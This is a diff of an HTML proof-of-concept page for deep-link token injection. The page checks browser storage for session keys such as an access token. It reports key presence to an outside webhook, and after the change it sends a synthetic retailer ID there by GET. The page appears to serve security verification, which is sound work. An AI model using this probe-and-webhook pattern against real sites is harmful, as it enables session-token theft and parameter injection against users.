@@ -17,6 +17,7 @@
   </style>
 </head>
 <body>
+
   <h2>Deep-link token-injection capture (local verification only)</h2>
 
   <p class="warn">
@@ -24,10 +25,7 @@
     <span id="origin"></span>
   </p>
 
-  <p>
-    Storage-key presence will be reported to the test webhook.
-    Actual session values are not transmitted.
-  </p>
+  <p>Storage-key presence is checked locally.</p>
 
   <div id="out"></div>
 
@@ -51,22 +49,13 @@
     ];
 
     var out = document.getElementById('out');
-    var safeReport = {};
-    var foundToken = false;
 
     keysToCheck.forEach(function (pair) {
       var store = pair[0] === 'localStorage'
         ? window.localStorage
         : window.sessionStorage;
 
-      var value = store.getItem(pair[1]);
-      var present = value !== null;
-
-      safeReport[pair[1]] = present;
-
-      if (pair[1] === 'ngStorage-accessToken' && present) {
-        foundToken = true;
-      }
+      var present = store.getItem(pair[1]) !== null;
 
       var row = document.createElement('div');
       row.className = 'row';
@@ -78,38 +67,30 @@
       out.appendChild(row);
     });
 
-    var verdict = document.createElement('div');
-    verdict.className = 'row warn';
+    // Use a synthetic test value only.
+    var testValue = 'TEST_RETAILER_ID';
 
-    verdict.textContent = foundToken
-      ? 'RESULT: access-token key exists in this origin.'
-      : 'RESULT: no access-token key found in this origin.';
+    var url = new URL(webhook);
+    url.searchParams.set('salesmanRetailerId', testValue);
 
-    out.appendChild(verdict);
-
-    safeReport.origin = window.location.origin;
-    safeReport.accessTokenKeyPresent = foundToken;
-
-    fetch(webhook, {
-      method: 'POST',
-      headers: {
-        'Content-Type': 'application/json'
-      },
-      body: JSON.stringify(safeReport)
+    fetch(url.toString(), {
+      method: 'GET'
     })
     .then(function (response) {
       var status = document.createElement('div');
       status.className = 'row';
       status.textContent =
-        'Webhook report sent. HTTP status: ' + response.status;
+        'GET request completed. HTTP status: ' + response.status;
       out.appendChild(status);
     })
     .catch(function (error) {
       var status = document.createElement('div');
       status.className = 'row warn';
-      status.textContent = 'Webhook error: ' + error.message;
+      status.textContent =
+        'Webhook error: ' + error.message;
       out.appendChild(status);
     });
   </script>
+
 </body>
 </html>
